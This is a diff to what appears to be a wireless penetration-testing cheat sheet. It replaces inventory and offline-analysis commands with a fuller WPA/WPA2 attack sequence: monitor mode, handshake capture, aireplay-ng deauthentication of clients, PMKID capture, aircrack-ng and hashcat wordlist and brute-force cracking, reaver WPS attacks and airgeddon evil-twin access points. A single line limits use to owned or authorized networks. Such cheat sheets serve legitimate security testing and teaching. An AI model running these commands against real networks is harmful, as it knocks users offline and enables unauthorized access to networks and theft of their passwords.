@@ -37,60 +37,29 @@ Interface and channel changes affect the adapter's current connection. Use the i
 
 <details open>
 
-<summary>Adapter & Network Inventory</summary>
+<summary>Monitor Mode &amp; Discovery</summary>
 
-{% code title="Inspect wireless interfaces and drivers" overflow="wrap" %}
-```bash
-iw dev
-ip -br link
+{% code title="run before enabling monitor mode" overflow="wrap" %}
+```text
+sudo airmon-ng check kill
 ```
 {% endcode %}
 
-{% code title="Inspect supported wireless modes" overflow="wrap" %}
-```bash
-iw list
+{% code title="requires a monitor-capable card" overflow="wrap" %}
+```text
+sudo airmon-ng start wlan0
 ```
 {% endcode %}
 
-{% code title="List nearby networks through NetworkManager" overflow="wrap" %}
-```bash
-nmcli -f SSID,BSSID,CHAN,SIGNAL,SECURITY device wifi list
+{% code title="discovery" overflow="wrap" %}
+```text
+sudo airodump-ng wlan0mon
 ```
 {% endcode %}
 
-{% code title="Inspect a connected interface's link parameters" overflow="wrap" %}
-```bash
-iw dev wlan0 link
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Monitor Capture</summary>
-
-{% code title="Inspect processes that may conflict with monitor mode" overflow="wrap" %}
-```bash
-airmon-ng check
-```
-{% endcode %}
-
-{% code title="Start monitor mode on the selected adapter" overflow="wrap" %}
-```bash
-airmon-ng start wlan0
-```
-{% endcode %}
-
-{% code title="Capture a selected BSSID and channel" overflow="wrap" %}
-```bash
-airodump-ng --bssid 02:11:22:33:44:55 --channel 6 --write lab-capture wlan0mon
-```
-{% endcode %}
-
-{% code title="Stop monitor mode after capture" overflow="wrap" %}
-```bash
-airmon-ng stop wlan0mon
+{% code title="5GHz networks" overflow="wrap" %}
+```text
+sudo airodump-ng --band a wlan0mon
 ```
 {% endcode %}
 
@@ -98,29 +67,95 @@ airmon-ng stop wlan0mon
 
 <details open>
 
-<summary>Offline Evidence</summary>
+<summary>WPA/WPA2 Handshake Capture</summary>
 
-{% code title="Inspect EAPOL frames in a saved capture" overflow="wrap" %}
-```bash
-tshark -r lab-capture-01.cap -Y eapol
+{% code title="-w writes capture-01.cap" overflow="wrap" %}
+```text
+sudo airodump-ng --bssid AA:BB:CC:DD:EE:FF -c 6 -w capture wlan0mon
 ```
 {% endcode %}
 
-{% code title="Convert a capture to Hashcat WPA format" overflow="wrap" %}
-```bash
-hcxpcapngtool -o lab-wpa.22000 lab-capture-01.cap
+{% code title="authorized/owned networks only" overflow="wrap" %}
+```text
+sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c <client> wlan0mon
 ```
 {% endcode %}
 
-{% code title="Test a selected dictionary against captured WPA material" overflow="wrap" %}
-```bash
-hashcat -m 22000 lab-wpa.22000 candidates.txt
+{% code title="validation" overflow="wrap" %}
+```text
+aircrack-ng capture-01.cap
 ```
 {% endcode %}
 
-{% code title="Inspect recovered candidates from the potfile" overflow="wrap" %}
-```bash
-hashcat -m 22000 lab-wpa.22000 --show
+</details>
+
+<details open>
+
+<summary>PMKID (Clientless) Capture</summary>
+
+{% code title="works against PMKID-enabled APs" overflow="wrap" %}
+```text
+sudo hcxdumptool -i wlan0mon -o pmkid.pcapng --enable_status=1
+```
+{% endcode %}
+
+{% code title="modern unified format" overflow="wrap" %}
+```text
+hcxpcapngtool -o hash.22000 pmkid.pcapng
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Cracking</summary>
+
+{% code title="CPU" overflow="wrap" %}
+```text
+aircrack-ng -w rockyou.txt -b AA:BB:CC:DD:EE:FF capture-01.cap
+```
+{% endcode %}
+
+{% code title="hashcat mode 22000" overflow="wrap" %}
+```text
+hashcat -m 22000 hash.22000 rockyou.txt
+```
+{% endcode %}
+
+{% code title="targeted brute force" overflow="wrap" %}
+```text
+hashcat -m 22000 hash.22000 -a 3 ?d?d?d?d?d?d?d?d
+```
+{% endcode %}
+
+{% code title="backward compatibility" overflow="wrap" %}
+```text
+hashcat -m 2500 capture.hccapx wordlist.txt
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>WPS, Evil Twin &amp; Notes</summary>
+
+{% code title="slow; many APs rate-limit/lock" overflow="wrap" %}
+```text
+sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv
+```
+{% endcode %}
+
+{% code title="social-engineering AP attacks" overflow="wrap" %}
+```text
+sudo airgeddon
+```
+{% endcode %}
+
+{% code title="legal/ethics" overflow="wrap" %}
+```text
+# Only test networks you own or have explicit written authorization for
 ```
 {% endcode %}
 
